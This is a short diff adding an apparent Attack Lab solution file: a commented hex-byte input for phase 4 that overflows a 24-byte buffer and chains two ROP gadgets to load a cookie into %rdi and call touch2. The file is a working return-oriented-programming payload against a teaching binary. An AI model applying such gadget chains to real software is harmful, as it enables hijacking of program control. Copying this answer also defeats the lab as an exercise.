@@ -1,0 +1,22 @@
+/* Phase 4: ROP attack to call touch2 */
+/* Cookie: 0x754e7ddd */
+/* Gadget 1 (popq %rax): 0x555555555ce6 */
+/* Gadget 2 (movq %rax, %rdi): 0x555555555cc5 */
+/* touch2: 0x555555555b49 */
+
+/* 24 bytes buffer padding */
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+
+/* Gadget 1: popq %rax; nop; ret */
+e6 5c 55 55 55 55 00 00
+
+/* Cookie value */
+dd 7d 4e 75 00 00 00 00
+
+/* Gadget 2: movq %rax, %rdi; ret */
+c5 5c 55 55 55 55 00 00
+
+/* touch2 address */
+49 5b 55 55 55 55 00 00
